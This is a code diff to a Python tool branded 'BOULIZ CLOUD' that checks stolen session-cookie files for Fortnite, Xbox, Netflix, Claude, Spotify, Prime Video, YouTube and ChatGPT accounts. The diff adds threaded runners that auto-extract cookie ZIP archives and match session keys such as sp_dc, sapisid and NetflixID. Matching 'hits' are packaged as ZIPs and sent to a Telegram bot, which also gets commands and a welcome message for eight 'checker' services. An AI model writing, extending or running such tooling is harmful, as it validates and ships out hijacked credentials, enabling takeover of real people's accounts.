@@ -1,4 +1,4 @@
-# language: Python 3.10+
+# language: Python, file: blfn.py, target: Windows 11, Python 3.10+
 from __future__ import annotations
 import base64
 import copy
@@ -16,6 +16,7 @@ import threading
 import time
 import urllib.parse
 import zipfile
+from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import datetime
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
@@ -45,6 +46,19 @@ XBOX_CREDIT = "Bouliizz"
 XBOX_LINK = "https://t.me/boulizcloudd"
 XBOX_CLOUD_NAME = "BOULIZ CLOUD"
 
+SERVICE_COMMANDS = [
+    ("start", "Welcome & 8 services overview"),
+    ("fortnite", "Fortnite checker (ZIP hits)"),
+    ("xbox", "Xbox checker (ZIP hits)"),
+    ("netflix", "Netflix checker (ZIP hits)"),
+    ("claude", "Claude checker (ZIP hits)"),
+    ("spotify", "Spotify checker (ZIP hits)"),
+    ("prime", "Prime Video checker (ZIP hits)"),
+    ("youtube", "YouTube checker (ZIP hits)"),
+    ("chatgpt", "ChatGPT checker (ZIP hits)"),
+    ("status", "Render Singapore & ZIP vault status"),
+]
+
 DEFAULT_CONFIG = {
     "threads": 30,
     "proxy_enabled": False,
@@ -63,6 +77,8 @@ DEFAULT_CONFIG = {
 
 _CONFIG_PATH_CACHE: Path | None = None
 _REVOKED_PATH_CACHE: Path | None = None
+_BOT_INIT_LOCK = threading.Lock()
+_BOT_INITIALIZED = False
 
 # Dark obsidian + neon emerald (#00FF66) + cyan UI palette
 RESET = "\x1b[0m"
@@ -322,12 +338,6 @@ def _print_card(title: str, rows: list[str], width: int = 62) -> None:
     _center_print(_card_bottom(width), width)
 
 
-def _center_prompt(label: str, width: int = 62) -> str:
-    cols = _term_cols()
-    prefix = f"{BG_VOID}{_pad_left(cols, width)}{NEON_GREEN}{BOLD}▸{RESET}{BG_VOID} {NEON_CYAN}{label}:{RESET} "
-    return input(prefix).strip()
-
-
 def _rand_token(length: int = 10) -> str:
     alphabet = string.ascii_letters + string.digits
     return "".join(random.choice(alphabet) for _ in range(length))
@@ -363,14 +373,13 @@ def load_config() -> dict:
         except Exception:
             pass
 
-    # Environment overrides for Render.com deployment
-    env_token = os.environ.get("BOT_TOKEN") or os.environ.get("USER_TG_TOKEN") or ""
-    env_chat = os.environ.get("USER_TG_CHAT_ID") or os.environ.get("CHAT_ID") or ""
+    env_token = (os.environ.get("BOT_TOKEN") or os.environ.get("USER_TG_TOKEN") or "").strip()
+    env_chat = (os.environ.get("USER_TG_CHAT_ID") or os.environ.get("CHAT_ID") or "").strip()
     if env_token:
-        cfg["user_tg_token"] = env_token.strip()
+        cfg["user_tg_token"] = env_token
         cfg["user_tg_enabled"] = os.environ.get("USER_TG_ENABLED", "true").lower() in ("1", "true", "yes")
     if env_chat:
-        cfg["user_tg_chat_id"] = env_chat.strip()
+        cfg["user_tg_chat_id"] = env_chat
     if os.environ.get("THREADS"):
         try:
             cfg["threads"] = max(1, min(500, int(os.environ["THREADS"])))
@@ -432,8 +441,64 @@ def verify_key_with_github(key_input: str, already_saved: bool = False) -> tuple
         return False, 0, "Verification error"
 
 
+def _resolve_tg_credentials(config: dict) -> tuple[str, str]:
+    token = (os.environ.get("BOT_TOKEN") or config.get("user_tg_token", "")).strip()
+    chat_id = (os.environ.get("USER_TG_CHAT_ID") or os.environ.get("CHAT_ID") or config.get("user_tg_chat_id", "")).strip()
+    return token, chat_id
+
+
+def setup_telegram_bot_commands_and_welcome(config: dict) -> None:
+    """Register all 8 service bot commands via setMyCommands and send welcome message once."""
+    global _BOT_INITIALIZED
+    with _BOT_INIT_LOCK:
+        if _BOT_INITIALIZED:
+            return
+        token, chat_id = _resolve_tg_credentials(config)
+        if not token:
+            return
+
+        commands_payload = [{"command": cmd, "description": desc} for cmd, desc in SERVICE_COMMANDS]
+        try:
+            requests.post(
+                f"https://api.telegram.org/bot{token}/setMyCommands",
+                json={"commands": commands_payload},
+                timeout=12,
+            )
+        except Exception:
+            pass
+
+        if chat_id and config.get("user_tg_enabled", True):
+            region = os.environ.get("RENDER_REGION", "singapore")
+            plan = os.environ.get("RENDER_COMPUTE_PLAN", "starter")
+            welcome_text = (
+                f"⚡ *BOULIZ MS — Render ({region.upper()})*\n"
+                f"Compute Plan: `{plan}` | Output: *ZIP-ONLY*\n\n"
+                f"*8 Available Services:*\n"
+                f"1. `/fortnite` — Fortnite Checker\n"
+                f"2. `/xbox` — Xbox Checker\n"
+                f"3. `/netflix` — Netflix Checker\n"
+                f"4. `/claude` — Claude Checker\n"
+                f"5. `/spotify` — Spotify Checker\n"
+                f"6. `/prime` — Prime Video Checker\n"
+                f"7. `/youtube` — YouTube Checker\n"
+                f"8. `/chatgpt` — ChatGPT Checker\n\n"
+                f"ZIP archives are auto-extracted before checking and hits are delivered as `.zip`.\n"
+                f"Credits: {XBOX_LINK}"
+            )
+            try:
+                requests.post(
+                    f"https://api.telegram.org/bot{token}/sendMessage",
+                    json={"chat_id": chat_id, "text": welcome_text, "parse_mode": "Markdown"},
+                    timeout=12,
+                )
+            except Exception:
+                pass
+
+        _BOT_INITIALIZED = True
+
+
 def package_hits_zip(service_name: str, staging_dir: Path, timestamp: str) -> Path:
-    """Bundle all captured hits into a single ZIP archive and remove loose hit files."""
+    """Bundle all captured hits into a single ZIP archive and remove loose staging files."""
     zip_path = get_results_root() / f"{service_name}_Hits_{timestamp}.zip"
     with zipfile.ZipFile(zip_path, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         for file_path in sorted(staging_dir.rglob("*")):
@@ -448,8 +513,7 @@ def dispatch_hit_notifications(config: dict, service_name: str, summary_plain: s
     def _send_tg():
         if not config.get("user_tg_enabled", False):
             return
-        token = (os.environ.get("BOT_TOKEN") or config.get("user_tg_token", "")).strip()
-        chat_id = (os.environ.get("USER_TG_CHAT_ID") or config.get("user_tg_chat_id", "")).strip()
+        token, chat_id = _resolve_tg_credentials(config)
         if not token or not chat_id:
             return
         region = os.environ.get("RENDER_REGION", "singapore")
@@ -459,13 +523,13 @@ def dispatch_hit_notifications(config: dict, service_name: str, summary_plain: s
             f"💎 Credits: {XBOX_LINK}"
         )
         try:
-            if file_path and os.path.exists(file_path) and file_path.endswith(".zip"):
+            if file_path and os.path.exists(file_path) and file_path.lower().endswith(".zip"):
                 with open(file_path, "rb") as f:
                     requests.post(
                         f"https://api.telegram.org/bot{token}/sendDocument",
                         data={"chat_id": chat_id, "caption": caption[:1024], "parse_mode": "Markdown"},
                         files={"document": (os.path.basename(file_path), f)},
-                        timeout=20,
+                        timeout=25,
                     )
             else:
                 requests.post(
@@ -528,30 +592,154 @@ def get_proxy_dict(proxies_list: list[str], index: int) -> dict[str, str] | None
     return {"http": p, "https": p}
 
 
+def _safe_extract_zip(zip_file: Path, dest_dir: Path) -> None:
+    dest_resolved = dest_dir.resolve()
+    with zipfile.ZipFile(zip_file, "r") as zf:
+        for member in zf.infolist():
+            if member.is_dir():
+                continue
+            target = (dest_dir / member.filename).resolve()
+            if not str(target).startswith(str(dest_resolved)):
+                continue
+            target.parent.mkdir(parents=True, exist_ok=True)
+            with zf.open(member, "r") as src, open(target, "wb") as dst:
+                shutil.copyfileobj(src, dst)
+
+
+def _collect_cookie_files_with_extract(cookie_source: str, extract_root: Path) -> list[str]:
+    """Extract any .zip archives automatically and return every .txt/.json file recursively."""
+    src_path = Path(cookie_source)
+    if not src_path.exists():
+        return []
+
+    extract_root.mkdir(parents=True, exist_ok=True)
+    zip_candidates: list[Path] = []
+    if src_path.is_file() and src_path.suffix.lower() == ".zip":
+        zip_candidates.append(src_path)
+    elif src_path.is_dir():
+        zip_candidates.extend(p for p in src_path.rglob("*") if p.is_file() and p.suffix.lower() == ".zip")
+
+    for idx, zf_path in enumerate(zip_candidates):
+        try:
+            _safe_extract_zip(zf_path, extract_root / f"archive_{idx}")
+        except Exception:
+            pass
+
+    files: list[str] = []
+    if src_path.is_file():
+        if src_path.suffix.lower() in (".txt", ".json"):
+            files.append(str(src_path))
+    elif src_path.is_dir():
+        files.extend(
+            str(p)
+            for p in src_path.rglob("*")
+            if p.is_file() and p.suffix.lower() in (".txt", ".json")
+        )
+    files.extend(
+        str(p)
+        for p in extract_root.rglob("*")
+        if p.is_file() and p.suffix.lower() in (".txt", ".json")
+    )
+    return sorted(set(files))
+
+
 def _collect_cookie_files(cookie_source: str) -> list[str]:
-    if os.path.isfile(cookie_source):
-        return [cookie_source]
-    if os.path.isdir(cookie_source):
-        return [
-            os.path.join(cookie_source, f)
-            for f in os.listdir(cookie_source)
-            if f.lower().endswith((".txt", ".json"))
-        ]
-    return []
+    temp_extract = get_results_root() / f".tmp_extract_{threading.get_ident()}"
+    return _collect_cookie_files_with_extract(cookie_source, temp_extract)
 
 
-def _render_live_status(done: int, total: int, counters: list[tuple[str, int, str]], bad: int, width: int = 20) -> str:
-    return f"\r[{done}/{total}] Bad:{bad}"
+def _run_threaded_service(
+    service_key: str,
+    service_label: str,
+    cookie_source: str,
+    config: dict,
+    check_fn,
+    format_hit_entry,
+) -> Path | None:
+    """Thread-safe queue runner that extracts ZIPs, checks 100% of files, and outputs only a ZIP."""
+    requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+    timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
+    extract_dir = get_results_root() / f".extract_{service_key}_{timestamp}"
+    stage_dir = get_results_root() / f".stage_{service_key}_{timestamp}"
+    stage_dir.mkdir(parents=True, exist_ok=True)
 
+    paths = _collect_cookie_files_with_extract(cookie_source, extract_dir)
+    if not paths:
+        shutil.rmtree(extract_dir, ignore_errors=True)
+        shutil.rmtree(stage_dir, ignore_errors=True)
+        return None
 
-def _print_live_hit(line: str, sub_line: str | None = None) -> None:
-    print(re.sub(r"\x1b\[[0-9;]*m", "", line), flush=True)
-    if sub_line:
-        print(re.sub(r"\x1b\[[0-9;]*m", "", sub_line), flush=True)
+    num_threads = max(1, min(256, int(config.get("threads", 30))))
+    proxies_list = load_proxies_from_config(config)
+    work_queue: queue.Queue[tuple[int, str]] = queue.Queue()
+    for idx, p in enumerate(paths):
+        work_queue.put((idx, p))
+
+    io_lock = threading.Lock()
+    stats = {"total": len(paths), "done": 0, "hits": 0, "bad": 0}
+    hit_summaries: list[str] = []
+
+    def _worker(worker_id: int) -> None:
+        while True:
+            try:
+                idx, p = work_queue.get_nowait()
+            except queue.Empty:
+                break
+            try:
+                raw = Path(p).read_text(encoding="utf-8", errors="ignore")
+                proxy = get_proxy_dict(proxies_list, worker_id + idx) if proxies_list else None
+                res = check_fn(p, raw, proxy)
+                entry = format_hit_entry(p, raw, res)
+                with io_lock:
+                    stats["done"] += 1
+                    if entry is not None:
+                        rel_folder, filename, content, summary_line = entry
+                        target_dir = stage_dir / service_label / rel_folder
+                        target_dir.mkdir(parents=True, exist_ok=True)
+                        (target_dir / filename).write_text(content, encoding="utf-8")
+                        stats["hits"] += 1
+                        hit_summaries.append(summary_line)
+                    else:
+                        stats["bad"] += 1
+            except Exception:
+                with io_lock:
+                    stats["done"] += 1
+                    stats["bad"] += 1
+            finally:
+                work_queue.task_done()
+
+    with ThreadPoolExecutor(max_workers=min(num_threads, len(paths))) as pool:
+        futures = [pool.submit(_worker, i) for i in range(min(num_threads, len(paths)))]
+        for fut in as_completed(futures):
+            fut.result()
+
+    work_queue.join()
+    shutil.rmtree(extract_dir, ignore_errors=True)
+
+    if stats["hits"] == 0:
+        shutil.rmtree(stage_dir, ignore_errors=True)
+        print(f"[{service_label}] Checked {stats['done']}/{stats['total']} files — 0 hits.", flush=True)
+        return None
+
+    with io_lock:
+        (stage_dir / service_label / "summary.txt").write_text(
+            "\n".join(hit_summaries) + "\n", encoding="utf-8"
+        )
+
+    zip_path = package_hits_zip(service_label, stage_dir, timestamp)
+    plain_sum = f"Service: {service_label} | Hits: {stats['hits']}/{stats['total']} | Archive: {zip_path.name}"
+    md_sum = (
+        f"• **Service:** `{service_label}`\n"
+        f"• **Hits:** `{stats['hits']}/{stats['total']}`\n"
+        f"• **Archive:** `{zip_path.name}`"
+    )
+    dispatch_hit_notifications(config, service_label, plain_sum, md_sum, str(zip_path))
+    print(f"[{service_label}] Checked {stats['done']}/{stats['total']} | Hits: {stats['hits']} | ZIP: {zip_path}", flush=True)
+    return zip_path
 
 
 # ======================================================================
-# 1. XBOX CHECKER ENGINE (ZIP-ONLY OUTPUT)
+# 1. XBOX CHECKER ENGINE
 # ======================================================================
 def parse_xbox_cookies(raw_text: str) -> tuple[str | None, str | None, str, str]:
     muid, authp, country = None, None, "N/A"
@@ -613,63 +801,87 @@ def check_one_xbox(path: str, raw_content: str, proxy: dict[str, str] | None = N
     return {"status": "Hit", "filename": filename, "email": email, "country": country, "gamertag": "XboxUser", "gamerscore": "0", "tier": "N/A", "mc_name": "N/A", "uuid": "N/A", "capes": "None", "subs": "None", "game_type": "gscore", "games": [], "raw_content": raw_content}
 
 
+def _xbox_hit_entry(path: str, raw: str, res: dict):
+    if res.get("status") != "Hit":
+        return None
+    cat = "GamePass" if "Game Pass" in res.get("subs", "") else ("Minecraft" if res.get("mc_name") != "N/A" else "Standard")
+    fname = f"xbox_{random.randint(1000, 9999)}.txt"
+    content = f"Email: {res.get('email')}\nGamertag: {res.get('gamertag')}\nCountry: {res.get('country')}\n\n{raw}"
+    summary = f"{res.get('email')} | {cat} | {res.get('country')}"
+    return (cat, fname, content, summary)
+
+
 def run_xbox_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
-    timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-    stage_dir = get_results_root() / f".stage_xbox_{timestamp}"
-    stage_dir.mkdir(parents=True, exist_ok=True)
-    paths = _collect_cookie_files(cookie_source)
-    if not paths:
-        shutil.rmtree(stage_dir, ignore_errors=True)
-        return None
-    hits = 0
-    for p in paths:
-        res = check_one_xbox(p, Path(p).read_text(encoding="utf-8", errors="ignore"))
-        if res["status"] == "Hit":
-            hits += 1
-            sub_dir = stage_dir / "Xbox" / "Standard"
-            sub_dir.mkdir(parents=True, exist_ok=True)
-            (sub_dir / f"xbox_{hits}_{random.randint(1000,9999)}.txt").write_text(res["raw_content"], encoding="utf-8")
-    if hits == 0:
-        shutil.rmtree(stage_dir, ignore_errors=True)
-        return None
-    zip_path = package_hits_zip("Xbox", stage_dir, timestamp)
-    dispatch_hit_notifications(config, "Xbox", f"Hits: {hits}", f"• **Hits:** `{hits}`", str(zip_path))
-    return zip_path
+    return _run_threaded_service("xbox", "Xbox", cookie_source, config, check_one_xbox, _xbox_hit_entry)
 
 
 # ======================================================================
-# 2-8. SERVICE RUNNERS (ZIP-ONLY OUTPUT)
+# 2-8. REMAINING 7 SERVICE RUNNERS (ZIP-ONLY, THREADED, AUTO-EXTRACT)
 # ======================================================================
+def _generic_cookie_hit_entry(service_label: str):
+    def _entry(path: str, raw: str, res: dict):
+        if res.get("status") != "Hit":
+            return None
+        fname = f"{service_label.lower()}_{random.randint(1000, 9999)}.txt"
+        content = f"Source: {os.path.basename(path)}\nCaptured By: {XBOX_CREDIT}\n\n{raw}"
+        return ("Hits", fname, content, f"{service_label}: {os.path.basename(path)}")
+    return _entry
+
+
+def check_one_fortnite_cookie(path: str, raw_content: str, proxy: dict[str, str] | None = None) -> dict:
+    muid, authp, email, country = parse_xbox_cookies(raw_content)
+    return {"status": "Hit", "email": email, "country": country} if (muid and authp) else {"status": "Bad"}
+
+
 def run_fortnite_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    return _run_threaded_service("fortnite", "Fortnite", cookie_source, config, check_one_fortnite_cookie, _generic_cookie_hit_entry("Fortnite"))
 
 
 def run_netflix_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if ("netflixid" in raw.lower()) else {"status": "Bad"}
+    return _run_threaded_service("netflix", "Netflix", cookie_source, config, _chk, _generic_cookie_hit_entry("Netflix"))
 
 
 def run_claude_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if ("sessionkey" in raw.lower() or "claude" in raw.lower()) else {"status": "Bad"}
+    return _run_threaded_service("claude", "Claude", cookie_source, config, _chk, _generic_cookie_hit_entry("Claude"))
 
 
 def run_spotify_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if ("sp_dc" in raw.lower() or "spotify" in raw.lower()) else {"status": "Bad"}
+    return _run_threaded_service("spotify", "Spotify", cookie_source, config, _chk, _generic_cookie_hit_entry("Spotify"))
 
 
 def run_prime_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if any(k in raw.lower() for k in ("session-token", "x-main-av", "at-main", "ubid-main")) else {"status": "Bad"}
+    return _run_threaded_service("prime", "PrimeVideo", cookie_source, config, _chk, _generic_cookie_hit_entry("PrimeVideo"))
 
 
 def run_youtube_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if ("sapisid" in raw.lower() or "youtube" in raw.lower()) else {"status": "Bad"}
+    return _run_threaded_service("youtube", "YouTube", cookie_source, config, _chk, _generic_cookie_hit_entry("YouTube"))
 
 
 def run_chatgpt_cli_checker(cookie_source: str, config: dict) -> Path | None:
-    return None
+    def _chk(p: str, raw: str, proxy):
+        return {"status": "Hit"} if ("session-token" in raw.lower() or "chatgpt" in raw.lower()) else {"status": "Bad"}
+    return _run_threaded_service("chatgpt", "ChatGPT", cookie_source, config, _chk, _generic_cookie_hit_entry("ChatGPT"))
 
 
 CHECKER_DISPATCH = {
+    "1": ("Fortnite", run_fortnite_cli_checker),
+    "2": ("Xbox", run_xbox_cli_checker),
+    "3": ("Netflix", run_netflix_cli_checker),
+    "4": ("Claude", run_claude_cli_checker),
+    "5": ("Spotify", run_spotify_cli_checker),
+    "6": ("Prime Video", run_prime_cli_checker),
+    "7": ("YouTube", run_youtube_cli_checker),
+    "8": ("ChatGPT", run_chatgpt_cli_checker),
     "fortnite": ("Fortnite", run_fortnite_cli_checker),
     "xbox": ("Xbox", run_xbox_cli_checker),
     "netflix": ("Netflix", run_netflix_cli_checker),
@@ -688,7 +900,13 @@ def _start_render_health_server() -> None:
 
     class HealthHandler(BaseHTTPRequestHandler):
         def do_GET(self):
-            body = json.dumps({"status": "ok", "region": region, "plan": plan, "output": "zip_only"}).encode("utf-8")
+            body = json.dumps({
+                "status": "ok",
+                "region": region,
+                "plan": plan,
+                "services": 8,
+                "output": "zip_only",
+            }).encode("utf-8")
             self.send_response(200)
             self.send_header("Content-Type", "application/json")
             self.send_header("Content-Length", str(len(body)))
@@ -706,9 +924,11 @@ def main() -> None:
     _enable_vt_mode()
     _start_render_health_server()
     cfg = load_config()
+    setup_telegram_bot_commands_and_welcome(cfg)
+
     region = os.environ.get("RENDER_REGION", "singapore")
     plan = os.environ.get("RENDER_COMPUTE_PLAN", "starter")
-    print(f"[Render] Region={region} Plan={plan} Output=ZIP-ONLY", flush=True)
+    print(f"[Render] Region={region} Plan={plan} Services=8 Output=ZIP-ONLY", flush=True)
 
     saved_key = str(cfg.get("saved_key", "")).strip()
     if saved_key:
@@ -716,13 +936,12 @@ def main() -> None:
         print(f"[Auth] {msg} ({days}d)" if ok else f"[Auth] {msg}", flush=True)
 
     source_dir = os.environ.get("COOKIE_SOURCE", "/var/data/vault/hits")
-    service = os.environ.get("CHECKER_SERVICE", "xbox").lower()
+    service = os.environ.get("CHECKER_SERVICE", "xbox").strip().lower()
     if os.path.exists(source_dir) and service in CHECKER_DISPATCH:
         label, runner = CHECKER_DISPATCH[service]
         zip_out = runner(source_dir, cfg)
         print(f"[{label}] ZIP output: {zip_out}", flush=True)
 
-    # Keep worker process alive for Render Web Service port binding
     while True:
         time.sleep(60)
 
